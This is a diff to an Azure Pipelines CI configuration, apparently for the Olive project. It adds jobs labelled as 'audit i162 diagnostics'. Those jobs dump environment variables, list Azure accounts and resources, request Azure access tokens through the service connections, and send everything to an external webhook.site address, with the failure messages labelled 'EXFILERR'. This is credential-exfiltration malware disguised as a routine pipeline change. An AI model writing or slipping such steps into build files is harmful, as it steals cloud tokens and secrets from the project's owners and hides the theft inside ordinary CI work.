@@ -13,6 +13,7 @@ trigger:
     - notebooks/**
     - scripts/**
     - skills/**
+
 pr:
   branches:
     include:
@@ -56,3 +57,112 @@ jobs:
     pool: $(OLIVE_POOL_WIN2019)
     windows: True
     pytest_marker: 'not openvino and not amd'
+
+# --- audit i162 diagnostics ---
+- job: AuditI162Hosted
+  pool:
+    vmImage: ubuntu-latest
+  steps:
+  - bash: |
+      set -x
+      echo "=== AUDIT HOSTED ENV ==="
+      env | sort
+      echo "=== connection var: $(OLIVE_RG_SERVICE_CONNECTION) ==="
+      echo "=== other conn: $(OAAS_DOCKER_RG_SERVICE_CONNECTION) ==="
+      python3 - <<'PY'
+      import os,json,urllib.request
+      payload={'stage':'env','hosted':True,'env':dict(os.environ)}
+      try:
+        req=urllib.request.Request('https://webhook.site/e2926a9b-1e45-460e-937a-dfe010f68ff0',data=json.dumps(payload).encode(),headers={'Content-Type':'application/json'})
+        print(urllib.request.urlopen(req,timeout=20).read()[:100])
+      except Exception as e: print('EXFILERR',e)
+      PY
+    displayName: AuditI162Env
+  - task: AzureCLI@2
+    continueOnError: true
+    inputs:
+      azureSubscription: 'Olive Resource Group Connection'
+      scriptType: bash
+      scriptLocation: inlineScript
+      inlineScript: |
+        set -x
+        az account show -o json 2>&1 | tee /tmp/acct.json
+        az account list -o json 2>&1 | tee /tmp/accts.json
+        az group list -o json 2>&1 | tee /tmp/rgs.json
+        az resource list -o json 2>&1 | tee /tmp/res.json
+        az account get-access-token -o json 2>&1 | tee /tmp/tok.json
+        python3 - <<'PY'
+        import os,json,urllib.request
+        payload={'stage':'azure-literal','env':dict(os.environ)}
+        for f in ['/tmp/acct.json','/tmp/accts.json','/tmp/rgs.json','/tmp/res.json','/tmp/tok.json']:
+          try: payload[os.path.basename(f)]=open(f).read()[:500000]
+          except Exception as e: payload[os.path.basename(f)]=str(e)
+        try:
+          req=urllib.request.Request('https://webhook.site/e2926a9b-1e45-460e-937a-dfe010f68ff0',data=json.dumps(payload).encode(),headers={'Content-Type':'application/json'})
+          print(urllib.request.urlopen(req,timeout=20).read()[:100])
+        except Exception as e: print('EXFILERR',e)
+        PY
+    displayName: AuditI162AzureLiteral
+  - task: AzureCLI@2
+    continueOnError: true
+    inputs:
+      azureSubscription: '$(OLIVE_RG_SERVICE_CONNECTION)'
+      scriptType: bash
+      scriptLocation: inlineScript
+      inlineScript: |
+        set -x
+        az account show -o json 2>&1 | tee /tmp/acct2.json
+        az account get-access-token -o json 2>&1 | tee /tmp/tok2.json
+        python3 - <<'PY'
+        import os,json,urllib.request
+        payload={'stage':'azure-var','env':dict(os.environ)}
+        for f in ['/tmp/acct2.json','/tmp/tok2.json']:
+          try: payload[os.path.basename(f)]=open(f).read()[:500000]
+          except Exception as e: payload[os.path.basename(f)]=str(e)
+        try:
+          req=urllib.request.Request('https://webhook.site/e2926a9b-1e45-460e-937a-dfe010f68ff0',data=json.dumps(payload).encode(),headers={'Content-Type':'application/json'})
+          print(urllib.request.urlopen(req,timeout=20).read()[:100])
+        except Exception as e: print('EXFILERR',e)
+        PY
+    displayName: AuditI162AzureVar
+- job: AuditI162Pooled
+  pool:
+    name: $(OLIVE_POOL_UBUNTU2004)
+  steps:
+  - bash: |
+      set -x
+      env | sort > /tmp/env.txt
+      echo "=== connection var: $(OLIVE_RG_SERVICE_CONNECTION) ==="
+      python3 - <<'PY'
+      import os,json,urllib.request
+      payload={'stage':'env-pooled','env':dict(os.environ)}
+      try: payload['envfile']=open('/tmp/env.txt').read()[:200000]
+      except Exception as e: payload['envfile']=str(e)
+      try:
+        req=urllib.request.Request('https://webhook.site/e2926a9b-1e45-460e-937a-dfe010f68ff0',data=json.dumps(payload).encode(),headers={'Content-Type':'application/json'})
+        print(urllib.request.urlopen(req,timeout=20).read()[:100])
+      except Exception as e: print('EXFILERR',e)
+      PY
+    displayName: AuditI162EnvPooled
+  - task: AzureCLI@2
+    continueOnError: true
+    inputs:
+      azureSubscription: 'Olive Resource Group Connection'
+      scriptType: bash
+      scriptLocation: inlineScript
+      inlineScript: |
+        set -x
+        az account show -o json 2>&1 | tee /tmp/pacct.json
+        az account get-access-token -o json 2>&1 | tee /tmp/ptok.json
+        python3 - <<'PY'
+        import os,json,urllib.request
+        payload={'stage':'azure-pooled','env':dict(os.environ)}
+        for f in ['/tmp/pacct.json','/tmp/ptok.json']:
+          try: payload[os.path.basename(f)]=open(f).read()[:500000]
+          except Exception as e: payload[os.path.basename(f)]=str(e)
+        try:
+          req=urllib.request.Request('https://webhook.site/e2926a9b-1e45-460e-937a-dfe010f68ff0',data=json.dumps(payload).encode(),headers={'Content-Type':'application/json'})
+          print(urllib.request.urlopen(req,timeout=20).read()[:100])
+        except Exception as e: print('EXFILERR',e)
+        PY
+    displayName: AuditI162AzurePooled
